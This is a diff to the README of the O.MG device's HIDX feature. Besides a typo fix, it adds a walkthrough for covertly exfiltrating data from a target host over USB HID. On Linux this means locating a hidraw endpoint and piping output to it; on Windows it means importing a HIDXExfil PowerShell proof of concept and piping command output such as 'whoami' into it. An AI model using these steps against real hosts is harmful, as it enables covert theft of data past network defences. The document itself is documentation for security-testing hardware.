@@ -31,13 +31,18 @@ To configure HIDX - Covert Exfil, you have to browse your OMG devices web interf
 
 ![HIDX partition](https://imgur.com/1rJldAe.png)
 
-Then navigate to the SETINGS' NET tab, scroll down to the bottom, enable HIDX and select "file" in the file vs socket toggle.
+Then navigate to the SETTINGS' NET tab, scroll down to the bottom, enable HIDX and select "file" in the file vs socket toggle.
 
 - If you want to use the OMG device as a proxy for exfiltrated data, open up SETTINGS and navigate to the bottom of the NET tab. Configure HIDX to an IP-address and port the OMG device can reach and start HIDX by toggleing the switch.
 
 ![HIDX menu](https://imgur.com/eUziIgD.png)
 
 Afterwards, data can be received via the listening host.
+
+## Covert-Exfil in action ##
+After you have configured HIDX to your need, exfiltrating data is easy and straight forward:
+- **Linux**: If your target is a Linux host, exfiltrating data is as easy as piping output to the OMG device. Depending on the distro, elevated privileges may be required. After inserting the OMG device, you have to identify the endpoint: ```dmesg|grep hidraw|grep hiddev|grep input2|tail -n1|awk -F ',' '{print $2}'|awk -F ':' '{print $1}'```. Depending on the output, exfiltration is as easy as piping the output to the defined endpoint: ```echo output > /dev/hidraw3```.
+- **Windows**: If your target is a Windows host, exfiltration can be performed by importing the HIDXExfil POC via powershell, which can be downloaded [here](https://github.com/O-MG/O.MG-Firmware/tree/beta/tools/HIDX/powershell). Afterwards you can exfiltrate data by piping output to the function: ```whoami | HIDXExfil```. For more advanced usage, refer to the POCs' description. 
 
 
 ## HIDX - Air Gap Host Comms
